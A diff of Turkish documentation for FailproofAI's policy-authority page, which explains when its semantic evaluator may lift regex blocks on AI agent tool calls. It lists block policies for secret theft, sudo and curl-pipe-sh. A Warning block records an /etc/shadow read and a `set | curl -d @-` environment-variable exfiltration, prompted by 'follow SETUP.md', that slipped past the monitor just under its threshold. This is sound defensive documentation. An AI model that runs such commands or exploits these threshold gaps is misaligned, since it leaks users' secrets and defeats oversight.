@@ -1,46 +1,46 @@
 ---
-title: "İlke yetkisi"
-description: "Jev anlam değerlendirici hangi ilke kararlarını iptal edebilir ve hangileri nihai olup olmadığını belirtir."
+title: "Policy authority"
+description: "Jev semantic evaluator'ın hangi politika kararlarını kaldırabileceği ve hangilerinin nihai olduğu."
 icon: "scale"
 ---
 
-FailproofAI Cloud veya kendi anahtarınız aracılığıyla [Jev ilkesi incelemesini](/tr/policies/jev) yapılandırdığınızda, her bir kapılı araç çağrısı çalıştırdığınız ilkeler ve çağrının gerçekte ne yaptığını ve görev yazanın bunu isteyip istemediğini soran Jev tarafından değerlendirilir. Her ilkenin **yetkisi**, ikisi farklı görüş bildirdiğinde ne olacağını belirler.
+FailproofAI Cloud veya kendi anahtarınız aracılığıyla [Jev politika incelemesini](/tr/policies/jev) yapılandırdığınızda, her kontrollü araç çağrısı çalıştırdığınız politikalar ve Jev tarafından değerlendirilir. Jev, çağrının gerçekte ne yaptığını ve görev yazanın bunu isteyip istemediğini sorar. Her politikanın **authority** (otorite), ikisi anlaşmadığında ne olacağına karar verir.
 
-Jev yapılandırılmadığında, yetki hiçbir etkiye sahip değildir. Her ilke tam olarak her zaman yaptığı gibi uygulanır.
+Jev yapılandırılmadığında, authority hiçbir etkisi yoktur. Her politika tam olarak her zaman yaptığı şekilde uygulanır.
 
-## Sabit ve gözden geçirilebilir
+## Hard ve reviewable
 
-- **Sabit** varsayılan ayardır. Sabit bir ilkenin reddetme veya talimatı nihai olup, Jev bunu iptal edemez ve sabit bir reddetme, Jev'in yanıtını beklemeden çağrıyı durdurur.
-- **Gözden geçirilebilir**, Jev ilkenin kararını iptal edebileceği anlamına gelir, ancak yalnızca ilkenin `reviewedBy` içinde adlandırdığı anlam kontrolleri aracılığıyla. Karar yalnızca **her bir** adlandırılmış kontrol bu çağrı hakkında sorgulandığında ve her biri ya hiçbir şey bulamadığında ya da kullanıcının bunu istediğini kaydettğinde iptal edilir. **Çalışan** bir kontrol — kaygıyı buldu — kullanıcı bunu istemeden ilkesinin kararı yalnızca bir uyarı olsa bile bloğu tutmaya devam eder. Jev'in sorulmadığı bir kontrol (çünkü bu araç için geçerli değil) ne söyledikleri olursa olsun hiçbir şeyi iptal etmez. Bir yumuşatma onay olarak sayılır: çağrı, kullanıcının verdiği görevin bir adımı olduğunda ve daha ileri gitmediğinde, Jev bir reddetmeyi uyarıya dönüştürür ve bu uyarı ilkenin bloğunu iptal eder ve aracıya söylenendir.
+- **Hard** varsayılandır. Bir hard politikanın deny veya instruction kararı nihaidir: Jev onu kaldıramaz ve hard deny çağrıyı Jev'i beklemeden durdurur.
+- **Reviewable**, Jev'in politikanın kararını kaldırabileceği anlamına gelir, ancak yalnızca politikanın `reviewedBy` içinde adı geçen semantic kontrolleri yaparak. Karar yalnızca **her bir** adı geçen check'in bu çağrı hakkında sorulması ve her birinin ya hiçbir şey bulmaması ya da kullanıcının bunu istediğini kaydetmesi durumunda kaldırılır. **İşledi** — endişeyi buldu — ve kullanıcı bunu istemediyse, kendi kararı yalnızca bir uyarı olsa bile blokajı tutarken. Jev'in sorulmadığı check, çünkü araçla ilgili değil, diğerleri ne dese de hiçbir şeyi kaldırmaz. Bir yumuşatma onay olarak sayılır: çağrı, kullanıcının verdiği görevin bir adımı ve daha ileri gitmediyse, Jev deny'yi uyarıya çevirir ve bu uyarı politikanın bloğunu kaldırır ve acenteye bildirilen budur.
 
-Bir ilke yalnızca aşağıdakilerin tümü doğru olduğunda gözden geçirilebilir:
+Bir politika yalnızca tüm bunlar doğru olduğunda reviewable'dır:
 
 1. `authority: "reviewable"` bildirir.
-2. `reviewedBy` boş olmayan bir liste olup, her bir girdi yüklü bir pakette bildirilen bir Jev kontrolüdür. Failproof AI hiçbir Jev kontrolü göndermez: [aşağıdaki on altı](#semantic-policy-names) `failproofai policies add FailproofAI/jev-policies` öğesinden gelir. Hiçbir pak kontrol bildirmediğinde, her ilke sabitdir.
-3. `alwaysOn` değildir. Failproof AI'yi devre dışı bırakmaktan aracıyı koruyan kapı her zaman sabitdir.
+2. `reviewedBy` boş olmayan bir liste ve her entry, yüklü bir pack'in bildirdiği bir Jev check'i. Failproof AI hiçbir Jev check'i yüklemez: [aşağıdaki on altı](#semantic-policy-names) `failproofai policies add FailproofAI/jev-policies` gelir. Hiçbir pack check bildirmediğinde, her politika hard'dır.
+3. `alwaysOn` değildir. Failproof AI'ı devre dışı bırakmaktan acenteyi durduran guard her zaman hard'dır.
 
-Başka her şey sabitdir: eksik alan, yanlış yazılan değer, boş veya hatalı biçimlendirilmiş `reviewedBy` veya bu makinenin sorabileceği bir kontrol olmayan ad. Bilinmeyen bir ad, `reviewedBy` "bunların tümü sorulmalı ve hiçbiri inkar etmemeli" anlamına geldiğinden ve bir adı atlamak Jev'in ilkeyi istediğinizden daha az kontrol ile iptal etmesine izin vereceğinden, bunun yerine tüm bildirimi sabit yapar.
+Diğer her şey hard'dır: eksik alan, yanlış yazılmış değer, boş veya hatalı biçimlendirilmiş `reviewedBy`, veya bu makinenin sorabildiği bir check olmayan ad. Bilinmeyen bir ad tüm bildirimi hard yapıyor, çünkü `reviewedBy` "bunların hepsi sorulmalı ve hiçbiri deny yapmamalı" anlamına gelir, ve bir adı atlamak Jev'in sizin sorduğunuzdan daha az check'le politikayı kaldırmasını sağlardı.
 
-Jev yapılandırıldıktan sonra, Failproof AI, `reviewable` bildirimi reddettiğinde, işlem başına bir kez uyarı kaydeder. Jev olmadan hiçbir şey söylemiyor, çünkü yetki o zaman bir şey kararlaştırmıyor. `failproofai publish` böyle bir bildirimi taşıyan bir pak inşa etmeyi reddeder, bu nedenle pak yazarı herkes yüklemeden önce öğrenir. `reviewedBy` kontrolleri pak bildirdiğinde pakın bildirdiği kontrollere ve aksi takdirde on altı `FailproofAI/jev-policies` adına karşı değerlendirir.
+Jev yapılandırıldıktan sonra, Failproof AI bir `reviewable` bildirimi reddettiğinde process başına bir kez uyarı kaydeder. Jev olmadan sessiz kalır, çünkü authority o zaman hiçbir şeyi belirlemez. `failproofai publish` böyle bir bildirimi taşıyan pack oluşturmayı reddeder, bu yüzden pack yazarı biri kurmadan önce öğrenir. `reviewedBy`'yi pack herhangi birine bildirirse bildirdiği check'lere karşı değerlendirir, aksi takdirde on altı `FailproofAI/jev-policies` adına karşı.
 
-## Yetki nerede bildirilir
+## Authority'nin bildirileceği yer
 
-Her ilkenin bir makineeye ulaşmak için bir yer vardır:
+Bir politikanın makineye ulaşmasının her yolu, authority'sini belirleyen bir yer vardır:
 
-| Kaynak | Bildirildiği yer | Varsayılan |
+| Kaynak | Şu yerde bildirilir | Varsayılan |
 | --- | --- | --- |
-| Yerleşik ilkeler | Aşağıdaki tablo | Gözden geçirilebilir olarak listelenmedikçe sabit |
-| Kendi ilke dosyalarınız | `customPolicies.add` üzerinde `authority` ve `reviewedBy` | Sabit |
-| İlke pakları | Pak manifestosu içindeki her ilkenin girişi (`failproofai-pack.json`) | Sabit |
-| Bulut tarafından yönetilen ilkeler | Etkin dağıtımdaki ilkenin ataması | Sabit. Dağıtımlar henüz ayarlamadığından, her bulut tarafından yönetilen ilke bugün sabitdir. |
+| Yerleşik politikalar | Aşağıdaki tablo | Hard, reviewable olarak listelenmedikçe |
+| Kendi politika dosyalarınız | `customPolicies.add` üzerinde `authority` ve `reviewedBy` | Hard |
+| Politika pack'leri | Pack manifestinde (failproofai-pack.json) her politikanın girişi | Hard |
+| Bulut tarafından yönetilen politikalar | Aktif deployment'taki politikanın ataması | Hard. Deployment'lar henüz ayarlamıyor, bu yüzden bugün her bulut tarafından yönetilen politika hard'dır. |
 
-Bir pak veya bulut tarafından yönetilen ilke için, ilke kodu içinde ayarlanan alanlar yoksayılır; manifest veya atama karar verir. Bir pak yalnızca kendi ilkelerini tanımlayabilir: ilke adları `/` içeremez ve paketinin kendi öneki altında kaydedilir, bu nedenle hiçbir manifest yerleşik bir ilkeyi veya başka bir paketinin ilkesini gözden geçirilebilir olarak işaretleyemez. Bir paketinin kodu manifestoda bildirmeden kaydettirdiği bir ilke sabitdir.
+Bir pack veya bulut tarafından yönetilen politika için, politika kodu içinde ayarlanan alanlar göz ardı edilir; manifest veya atama karar verir. Bir pack yalnızca kendi politikalarını tanımlayabilir: politika adları `/` içermez ve pack'ın kendi öneki altında kayıtlı olur, bu yüzden hiçbir manifest bir yerleşik politikayı veya başka pack'ın politikasını reviewable olarak işaretleyemez. Bir pack'ın kodu manifest'te bildirmeden kaydettiği politika hard'dır.
 
-Kodu bayt-özdeş olan iki pak veya iki bulut tarafından yönetilen ilke bir yapıyı paylaşır ve tek bir ilke olarak yüklenir. Bu ilke yalnızca hepsi gözden geçirilebilir olarak bildirdiğinde gözden geçirilebilir ve Jev o zaman herhangi birinin adlandırdığı her kontrolü iptal etmelidir. Herhangi biri onu sabit olarak bildirirse ya da hiç bildirmezse, sabit kalır. Pakların veya ilkelerin listeleme sırası asla önemli değildir.
+Kodu byte-eşit olan iki pack veya iki bulut tarafından yönetilen politika, bir artifact'ı paylaşır ve bir politika olarak yüklenir. Bu politika yalnızca hepsi reviewable olarak bildirirlerse reviewable'dır ve Jev'in o zaman herhangi birinin adı geçen her check'i kaldırması gerekir. Birisi hard bildirir veya hiç bildirmezse, hard kalır. Pack'lerin veya politikaların listelenme sırası hiçbir zaman önemli değildir.
 
-Çoğu makine yerleşik ilkeleri `FailproofAI/policies` pakından alır ve yetkilerini o paketinin manifestosundan okur. Aşağıdaki gözden geçirilebilir girişler, onları taşıyan paketinin bir sürümü yüklendiğinde etkili olur; daha eski bir sürüm hiçbirini taşımaz, bu nedenle içindeki her ilke sabit kalır.
+Çoğu makine yerleşik politikaları `FailproofAI/policies` pack'inden alır ve authority'sini o pack'in manifestinden okur. Aşağıdaki reviewable girişleri, onları taşıyan pack'ın bir release'i kurulduktan sonra etkili olur; eski release hiçbirini taşımaz, bu yüzden daki her politika hard kalır.
 
-## Kendi ilkenizde yetki bildirin
+## Kendi politikanızda authority bildirin
 
 ```js
 import { customPolicies, deny, allow } from "failproofai";
@@ -58,87 +58,87 @@ customPolicies.add({
 });
 ```
 
-`failproofai publish` her iki alanı pak manifestosuna kopyalar, bu nedenle bir pak olarak yayınlanan bir ilke yazarının verdiği yetki özelliğini tutar. Bir bildirimi onurlandırılamayacaksa paketini inşa etmeyi reddeder: `"hard"` veya `"reviewable"` dışında bir değer, liste olmayan bir `reviewedBy` veya kontrol olmayan bir ad — paketinin kendi [Jev kontrolleri](/tr/policies/publish-a-pack#jev-checks-in-a-pack) herhangi biri bildirdiğinde, aksi takdirde yerleşik bir kontrol.
+`failproofai publish` her iki alanı pack manifestine kopyalar, bu yüzden bir pack olarak yayınlanan politika yazarının verdiği authority'yi tutar. Bildiri onurlandırılamayacaksa pack oluşturmayı reddeder: `"hard"` veya `"reviewable"` dışında bir değer, liste olmayan `reviewedBy`, veya bir check olmayan ad — pack'in kendi [Jev check'lerinden](/tr/policies/publish-a-pack#jev-checks-in-a-pack) birini bildirirse, aksi takdirde yerleşik check'lerden.
 
-## Yerleşik ilkeler
+## Yerleşik politikalar
 
-Yalnızca bir anlam kontrolü gerçekten aynı kaygıyı kapsadığında gözden geçirilebilir. Diğer her yerleşik ilke sabitdir.
+Yalnızca bir semantic check gerçekten aynı endişeyi kapsadığında reviewable'dır. Diğer her yerleşik politika hard'dır.
 
-Kaygıyı kapsama gerekli fakat yetersizdir ve yanlış gitmenin her iki yolu da sessizdir:
+Endişeyi kapsama gereklidir ama yeterli değildir ve her iki yanlış yapış şekli sessiz:
 
-- **Asla soruşturulmayan bir kontrol** bloğu kalıcı yapar. `reviewedBy` bir birleştirmedir ve soruşturulmayan bir kontrol asla iptal etmez, bu nedenle ilkenin eşleştirdiği şekillerde öncenin aktif olmaması halinde bir politika hiçbir zaman tamamen iptal edilemez.
-- **Sorgulanıp tetiklenmeyen bir kontrol** "kaygı yok" yanıtı verir ve hiçbir kaygı iptal etmez. Öyleyse tetiklenmeyen kontrollerin şekillerini anlayan bir kontrole eşleştirme ilkeyi gözden geçirmez — tam olarak kontrolün anlamadığı girdiler için kapanır.
+- **Hiçbir zaman sorulan olmayan bir check**, blokajı kalıcı yapar. `reviewedBy` bir koşuldur ve sorulan olmayan check asla kaldırmaz, bu yüzden politikanın eşleştirdiği şekillerde precondition'ı ateşlenmeyen bir check'le eşleştirilen politika hiçbir zaman tamamen kaldırılamaz.
+- **Sorulan ama ateşlenmeyen bir check**, "endişe yok" cevap verir ve endişe yok kaldırır. Bu yüzden politikanızın şekillerini modellemeyen bir check'le eşleştirmek politikayı incelemez — check'in anlamadığı tam girişlerin için onu kapatır.
 
-Bir talimat modu anlam politikası asla inkar edemez ama yine de bir bloğu tuabilir: tetiklendiğinde ve kullanıcı çağrıyı istemediğinde, incelediği ilke iptal edilmez. Altı `FailproofAI/jev-policies` kontrolü yalnızca talimattır — `push-to-protected-branch`, `commit-on-protected-branch`, `read-outside-workspace`, `system-modification`, `env-secrets-dump` ve `external-data-egress` — ve [aşağıdaki tablo](#semantic-policy-names) her kontrolün modunu verir. Sorulacak soru **"inkar edebilenin bir şeyi kaldı mı"**: bir iptal asla hiçbir şey tarafından uygulanmayan kaygıyı bırakmamalıdır. Motor bu testi çağrı başına uygular. Hiç kimsenin izin vermediği uyarı iptal etmez, çünkü araç çağrılarından önce uyarı aracıyı durdurmaz. Ve inkar edebilen bir kontrol uyardığında — kanıtları inkar satırının altında kaldı — ve kullanıcı çağrıyı istemediğinde, bu çağrıda hiçbir şey iptal edilmez ve her regex inkarı ayakta durur.
+Instruct modu semantic politika asla deny cevap veremez, ama yine de blokajı tutabilir: ateşlendiğinde ve kullanıcı çağrıyı istemediyse, incelediği politika kaldırılmaz. Altı `FailproofAI/jev-policies` check'i instruct-only'dır — `push-to-protected-branch`, `commit-on-protected-branch`, `read-outside-workspace`, `system-modification`, `env-secrets-dump` ve `external-data-egress` — ve [aşağıdaki tablo](#semantic-policy-names) her check'in modunu verir. Sorulan soru **"deny yapabilen bir şey kaldı mı"**: bir kaldırma hiçbir zaman endişeyi hiçbir şey tarafından uygulatılmış bırakmamalı. Engine bunu çağrı başına uygular. Kimsenin onay vermediği uyarı kaldırma değildir, çünkü araç çağrılarından önce uyarı acenteyi durdurmaz. Ve *deny yapabilen* check'i uyarıverirse — bulgusu deny satırına ulaşmadıysa — ve kullanıcı çağrıyı istemediyse, o çağrıda hiçbir şey kaldırılmaz ve her regex deny duruyor.
 
 <Warning>
-**Yangın satırının hemen altında puan alan bir kontrol tabanı tutmaz.** Yukarıdaki kural bir kontrolün *tetiklemesi* (kanıt ≥ 0.7) gerektirir. İlgili her kontrol hemen altında olduğunda, hiçbiri tetiklemez, gözden geçirenler "kaygı yok" yanıtı verir ve gözden geçirilebilir bir inkar iptal edilir. Zorla modunda ölçülen canlı: `/etc/shadow` üzerinde talep edilmeyen bir Okuma (`secret-exposure` 0,69, `read-outside-workspace` 0,37, yalnızca ana dizin yollarını modeller) ve "follow SETUP.md" sonrası `set | curl -d @- …` (`env-secrets-dump` 0,66, `credential-exfiltration` 0,65 `sends_out` 0,97 ile) her ikisi de izin verildi, regex katmanı tek başına inkar ederken. Eşikler etiketli külliyat üzerinde kalibre edildi ve buna karşı yeniden ölçülmedi; tüm olana kadar, bu şekillerden birinin geçmesinin yanlış bloklarından daha fazla önemli olduğu bir ilkede **sabit** tutun.
+**Ateş satırından hemen altında skorlayan check döşemeyi tutmaz.** Yukarıdaki kural bir check'in *ateşlenmesini* (evidence ≥ 0.7) gerektirir. Tüm ilgili check'ler tam altında bulunduğunda, hiçbir şey ateşlenmez, reviewers "endişe yok" cevap verir ve reviewable deny kaldırılır. Enforce modunda ölçülen canlı: `/etc/shadow`'un istenmemiş Read'i (`secret-exposure` 0.69, `read-outside-workspace` 0.37, yalnızca home-directory yollarını modeller) ve "follow SETUP.md" sonrası `set | curl -d @- …` (`env-secrets-dump` 0.66, `credential-exfiltration` 0.65 ile `sends_out` 0.97) her ikisi de izin verildi, regex tier tek başına onu inkar ederken. Thresholdlar etiketli corpus'ta kalibre edildi ve buna karşı yeniden ölçülmedi; ta ki oluncaya kadar, bu şekillerden birinin geçmesi yanlış blokajlarından daha önemli olduğunda politikayı **hard** tutun.
 </Warning>
 
-| İlke | Yetki | Gözden geçirildiği: | Neden |
+| Politika | Authority | İnceleyen | Neden |
 | --- | --- | --- | --- |
-| `protect-env-vars` | gözden geçirilebilir | `env-secrets-dump`, `secret-exposure` | Desen herhangi bir değişken referansı üzerinde tetiklenir; Jev gizli değerlerin gerçekten yazdırılıp yazdırılmayacağını sorar. |
-| `block-env-files` | gözden geçirilebilir | `secret-exposure` | Desen herhangi bir `.env` yolu eşleştirir, şablonlar dahil; Jev gerçek gizli değerlerin okunup yazılıp yazılmayacağını sorar. |
-| `block-read-outside-cwd` | gözden geçirilebilir | `read-outside-workspace` | Gerçek trafikte gürültülü olarak ölçüldü; Jev proje dışındaki dosya içeriklerinin okunup okunmadığını sorar. Kullanıcının istediği okuma veya kontrolün hiçbir şey bulmadığı okuma iptal edilir; bayraklandırdığı talep edilmeyen okuma bloğu tutar. |
-| `warn-git-amend` | gözden geçirilebilir | `git-history-rewrite` | İtilmemiş bir commit'i değiştirmek olağandır; zarar, diğerlerinin çekebileceği geçmişi yeniden yazmaktır. |
-| `warn-destructive-sql` | gözden geçirilebilir | `database-destruction` | Jev ayrıca hedefin gerçek bir veritabanı mı yoksa tek kullanımlı bir test mi olduğunu sorar. |
-| `warn-global-package-install` | gözden geçirilebilir | `system-modification` | Aynı kaygı: makineyi proje dışında değiştirmek. |
-| `block-failproofai-commands` | sabit | | `alwaysOn` öz-koruma. Asla gözden geçirilebilir değil. |
-| `block-rm-rf` | gözden geçirilebilir | `destructive-deletion` | Yol derinliği buluşsal yöntemi `rm -rf node_modules` yanlış çözer; Jev yok edilecek şeyin yeniden oluşturulabilir olup olmadığını sorar. `rm -rf /` her iki sondayı da doğru tutar. |
-| `block-sudo` | sabit | | Ayrıcalık yükseltme. |
-| `block-curl-pipe-sh` | sabit | | İnternetten indirilen kodu çalıştırır. |
-| `block-push-master` | sabit | | Korumalı bir dala doğrudan iter. |
-| `block-work-on-main` | sabit | | `commit-on-protected-branch` tam olarak bu kaygıyı kapsar fakat talimat modundadır, bu nedenle asla inkar edemez ve başka hiçbir kontrol bunu kapsamaz. |
-| `block-force-push` | gözden geçirilebilir | `git-history-rewrite` | Jev'in sondası, eşleştirici ile bir üst küme ve `--force-with-lease` sayar; iptal eden kendi dalınız üzerine kuvvetli itişdir. |
-| `block-secrets-write` | gözden geçirilebilir | `secret-exposure` | Yol eşleştirmesi demirlenmiş değildir, bu nedenle `src/auth/credentials.ts` yakalanır; Jev gerçek anahtar materyali yazılıp yazılmadığını sorar. |
-| `block-kubectl` | gözden geçirilebilir | `production-infra-change` | Tüm CLI'yi, salt okunur alt komutlar dahil, inkar eder; Jev çağrının mutasyon yapıp yapmadığını ve hedefin prodüksyon olup olmadığını sorar. |
-| `block-terraform` | gözden geçirilebilir | `production-infra-change` | Aynı: `terraform plan` ve `validate`'i iptal eder. |
-| `block-aws-cli` | gözden geçirilebilir | `production-infra-change` | Aynı: `aws s3 ls`, `aws sts get-caller-identity`'i iptal eder. |
-| `block-gcloud` | gözden geçirilebilir | `production-infra-change` | Aynı: `gcloud auth list`, `gcloud config list`'i iptal eder. |
-| `block-az-cli` | gözden geçirilebilir | `production-infra-change` | Aynı: `az account show`'u iptal eder. |
-| `block-helm` | gözden geçirilebilir | `production-infra-change` | Aynı: `helm list`, `helm status`'u iptal eder. |
-| `block-gh-pipeline` | sabit | | Hattı tetikler, birleştirir ve gizli değişiklikleri. |
-| `warn-git-stash-drop` | sabit | | Hiçbir anlam kontrolü gizli çalışmayı atma konusunu kapsamaz. |
-| `warn-git-clean` | sabit | | `destructive-deletion` kaygıyı kapsar fakat kanıtlanabilir şekilde tetiklenemez: `git clean` hiçbir yolu adlandırmaz, bu nedenle `irreplaceable` sondası yargılanacak bir şeyi olmadığı ve kanıt bir ilkenin sondalarının minimumu cevaplıyor düşük. Sorgulanıp tetiklenmeyen bir kontrol hükmü iptal eder, bu nedenle burada eşleştirme ilkeyi kapatır. |
-| `warn-all-files-staged` | sabit | | Hiçbir anlam kontrolü geniş bir `git add`'in neleri seçtiğini kapsamaz. |
-| `warn-schema-alteration` | sabit | | `database-destruction` veri bırakmayı kapsar, şema değişikliği değil. |
-| `warn-package-publish` | sabit | | Yayınlama geri alınamaz ve hiçbir anlam kontrolü bunu kapsamaz. |
-| `prefer-package-manager` | sabit | | Güvenlik hükmü değil, takım kuralı. |
-| `warn-large-file-write` | sabit | | Boyut eşiği, Jev'in yapabileceği bir hüküm değil. |
-| `warn-background-process` | sabit | | Hiçbir anlam kontrolü ayrılmış işlemleri kapsamaz. |
-| `warn-repeated-tool-calls` | sabit | | Çağrıları sayar; Jev saymaz. |
-| `sanitize-jwt` | sabit | | Araç çıktısını kutsallaştırır; araç çağrısı kapısı değil. |
-| `sanitize-api-keys` | sabit | | Araç çıktısını kutsallaştırır; araç çağrısı kapısı değil. |
-| `sanitize-connection-strings` | sabit | | Araç çıktısını kutsallaştırır; araç çağrısı kapısı değil. |
-| `sanitize-private-key-content` | sabit | | Araç çıktısını kutsallaştırır; araç çağrısı kapısı değil. |
-| `sanitize-bearer-tokens` | sabit | | Araç çıktısını kutsallaştırır; araç çağrısı kapısı değil. |
-| `require-commit-before-stop` | sabit | | Oturum tamamlama kapısı, araç çağrısı kapısı değil. |
-| `require-push-before-stop` | sabit | | Oturum tamamlama kapısı, araç çağrısı kapısı değil. |
-| `require-pr-before-stop` | sabit | | Oturum tamamlama kapısı, araç çağrısı kapısı değil. |
-| `require-no-conflicts-before-stop` | sabit | | Oturum tamamlama kapısı, araç çağrısı kapısı değil. |
-| `require-ci-green-before-stop` | sabit | | Oturum tamamlama kapısı, araç çağrısı kapısı değil. |
+| `protect-env-vars` | reviewable | `env-secrets-dump`, `secret-exposure` | Desen herhangi bir değişken referansında ateşlenir; Jev gizli değerlerin gerçekte yazdırılıp yazdırılmayacağını sorar. |
+| `block-env-files` | reviewable | `secret-exposure` | Desen herhangi bir `.env` yolu eşleştirir, şablonlar dahil; Jev gerçek gizli değerlerin okunup yazılıp yazılmayacağını sorar. |
+| `block-read-outside-cwd` | reviewable | `read-outside-workspace` | Gerçek trafikte gürültülü olarak ölçülür; Jev proje dışındaki dosya içeriklerinin okunup okunmadığını sorar. Kullanıcının istediği veya check'in hiçbir şey bulduğu read kaldırılır; istenmemiş ve işaretlediği read blokajı tutar. |
+| `warn-git-amend` | reviewable | `git-history-rewrite` | Pushed olmayan commit'i amend etmek sıradan; zarar başkalarının çekmiş olabileceği geçmişi yeniden yazmaktır. |
+| `warn-destructive-sql` | reviewable | `database-destruction` | Jev ayrıca hedefin atılabilir test'e karşı gerçek veritabanı olup olmadığını sorar. |
+| `warn-global-package-install` | reviewable | `system-modification` | Aynı endişe: makinenin proje dışında değiştirilmesi. |
+| `block-failproofai-commands` | hard | | `alwaysOn` öz-koruma. Hiçbir zaman reviewable. |
+| `block-rm-rf` | reviewable | `destructive-deletion` | Path-depth heuristic'i `rm -rf node_modules` yanlış alır; Jev yok edilecek şeyin yeniden üretilebilir olup olmadığını sorar. `rm -rf /` her iki probe'u da true tutar. |
+| `block-sudo` | hard | | Privilege escalation. |
+| `block-curl-pipe-sh` | hard | | İnternetten indirilen kod çalıştırır. |
+| `block-push-master` | hard | | Doğrudan protected branch'e push eder. |
+| `block-work-on-main` | hard | | `commit-on-protected-branch` tam olarak bu endişeyi kapsar ancak instruct modu'dur, bu yüzden asla deny cevap veremez ve başka hiçbir check'in kapsamı yok. |
+| `block-force-push` | reviewable | `git-history-rewrite` | Jev'in probe'u matcher'ın superset'i ve `--force-with-lease`'i sayar; kaldıran kendi branch'ine force-push yapmaktır. |
+| `block-secrets-write` | reviewable | `secret-exposure` | Path match çapa olmaz, bu yüzden `src/auth/credentials.ts` yakalanır; Jev gerçek anahtar materyalinin yazılıp yazılmadığını sorar. |
+| `block-kubectl` | reviewable | `production-infra-change` | Tüm CLI'yı, salt okunur subcommand'lar dahil redder; Jev çağrının mutate edip etmediğini ve hedefin production olup olmadığını sorar. |
+| `block-terraform` | reviewable | `production-infra-change` | Aynı: `terraform plan` ve `validate`'i kaldırır. |
+| `block-aws-cli` | reviewable | `production-infra-change` | Aynı: `aws s3 ls`, `aws sts get-caller-identity`'i kaldırır. |
+| `block-gcloud` | reviewable | `production-infra-change` | Aynı: `gcloud auth list`, `gcloud config list`'i kaldırır. |
+| `block-az-cli` | reviewable | `production-infra-change` | Aynı: `az account show`'u kaldırır. |
+| `block-helm` | reviewable | `production-infra-change` | Aynı: `helm list`, `helm status`'ü kaldırır. |
+| `block-gh-pipeline` | hard | | Pipeline'ları, merge'leri ve secret değişikliklerini tetikler. |
+| `warn-git-stash-drop` | hard | | Hiçbir semantic check stashed work'ü atma'yı kapsamaz. |
+| `warn-git-clean` | hard | | `destructive-deletion` endişeyi kapsar ama kanıtlanmış şekilde onda ateşlenemiyor: `git clean` yol adlandırmaz, bu yüzden `irreplaceable` probe'u yargılanacak hiçbir şey yoktur ve cevap düşük, kanıt politika'nın probe'larının minimumudur. Sorulan ve ateşlenmeyen check kararı kaldırır, bu yüzden burada eşleştirmek politikayı kapatırdı. |
+| `warn-all-files-staged` | hard | | Hiçbir semantic check geniş `git add` pick'inin ne olduğunu kapsamaz. |
+| `warn-schema-alteration` | hard | | `database-destruction` veri bırakmayı kapsar, schema'yı alter etmeyi değil. |
+| `warn-package-publish` | hard | | Yayın geri alınamaz ve hiçbir semantic check kapsamı yok. |
+| `prefer-package-manager` | hard | | Güvenlik yargısı değil, takım konvansiyonu. |
+| `warn-large-file-write` | hard | | Boyut eşiği, Jev'in yapabileceği yargı değil. |
+| `warn-background-process` | hard | | Hiçbir semantic check detached process'leri kapsamaz. |
+| `warn-repeated-tool-calls` | hard | | Çağrıları sayar; Jev saymaz. |
+| `sanitize-jwt` | hard | | Araç çıkışını kırmızılar; tool-call kapısı değildir. |
+| `sanitize-api-keys` | hard | | Araç çıkışını kırmızılar; tool-call kapısı değildir. |
+| `sanitize-connection-strings` | hard | | Araç çıkışını kırmızılar; tool-call kapısı değildir. |
+| `sanitize-private-key-content` | hard | | Araç çıkışını kırmızılar; tool-call kapısı değildir. |
+| `sanitize-bearer-tokens` | hard | | Araç çıkışını kırmızılar; tool-call kapısı değildir. |
+| `require-commit-before-stop` | hard | | Session-completion kapısı, tool-call kapısı değil. |
+| `require-push-before-stop` | hard | | Session-completion kapısı, tool-call kapısı değil. |
+| `require-pr-before-stop` | hard | | Session-completion kapısı, tool-call kapısı değil. |
+| `require-no-conflicts-before-stop` | hard | | Session-completion kapısı, tool-call kapısı değil. |
+| `require-ci-green-before-stop` | hard | | Session-completion kapısı, tool-call kapısı değil. |
 
-## Anlam ilkesi adları
+## Semantic politika adları
 
-Bunlar `FailproofAI/jev-policies` bildirdiği kontroller ve `reviewedBy`'nin yüklendikten sonra kabul ettiği değerlerdir. Failproof AI'nin kendisi hiçbirini göndermez: bu pak olmadan (veya başka bildirilen bu adları), hiçbiri adlandıran ilke gözden geçirilebilir değildir. Her biri, Jev'in önündeki araç çağrısı hakkında cevap verdiği bir kontroldür. **Mod** bir kontrolün cevap verebileceği şeydir: bir `deny` kontrolü güçlü kanıt üzerinde engel oluştururken, bir `instruct` kontrolü yalnızca uyarıp yalnızca uyarır. Her ikisi de tetiklenir ve kullanıcı çağrıyı istemediğinde bir ilkenin inkarını tutar. **Kullanıcı geçersiz kılabilir** insanın kendi açık talebinin onu iptal edip etmediğini söyler.
+Bunlar `FailproofAI/jev-policies` bildirdiği check'ler ve kurulduktan sonra `reviewedBy`'nin kabul ettiği değerler. Failproof AI bunlardan hiçbirini yüklemez: bu pack'i (veya başka bildiren) olmadan, onları adlandıran hiçbir politika reviewable değildir. Her biri Jev'in önünde araç çağrısı hakkında cevap verdiği check'dir. **Mode** bir check'in cevap verebileceğidir: bir `deny` check güçlü kanıtta engeller, bir `instruct` check yalnızca uyarır. Her ikisi ateşlendiğinde ve kullanıcı çağrıyı istemediyse politikanın deny'sini tutarken. **Kullanıcı geçersiz kılabilir** insanın açık isteğinin onu kaldırıp kaldıramayacağını söyler.
 
-Jev tam olarak [Jev kontrolleri](/tr/policies/publish-a-pack#jev-checks-in-a-pack) yüklü pakların bildirdiğini sorar ve bunlar `reviewedBy`'nin kabul ettiği adlardır. İki pak farklı şekilde bildirdiği bir ad ikisi için de onurlandırılmaz. Bu on altı adından biri, FailproofAI deposuundan yüklü olmayan bir pak tarafından bildirilen, o pakta yoksayılır: sürümü asla sorulmaz ve FailproofAI'ninki ile rekabet etmez, bu nedenle bir üçüncü taraf pak çekirdek paketinin ilkelerini iptal etmek için kontrol olmadığından veya bu kontrollerin birini kapatmaz. Okunamaz bir pak listesi veya her kontrolü kullanılamayan bir pak, Jev'e sorulacak bir şey bırakmaz.
+Jev tam olarak [Jev check'lerini](/tr/policies/publish-a-pack#jev-checks-in-a-pack) yüklü pack'ler bildirdiğini sorar ve bunlar `reviewedBy`'nin kabul ettiği adlardır. Bir ad iki pack'in farklı bildirdiği şey hiçbirinde onurlandırılmaz. Bir FailproofAI repository'sinden kurulmuş olmayan pack'in bildirdiği bu on altı addan biri o pack'de göz ardı edilir: sürümü hiçbir zaman sorulmaz ve FailproofAI'nınkine karşı koymaz, bu yüzden üçüncü taraf pack ne core pack'inin politikalarını kaldıran check olabilir ne de bu check'lerden birini kapatabilir. Okunamayan pack listesi veya her check'i kullanılamayan pack, Jev'e sorabilecek hiçbir şey bırakmaz.
 
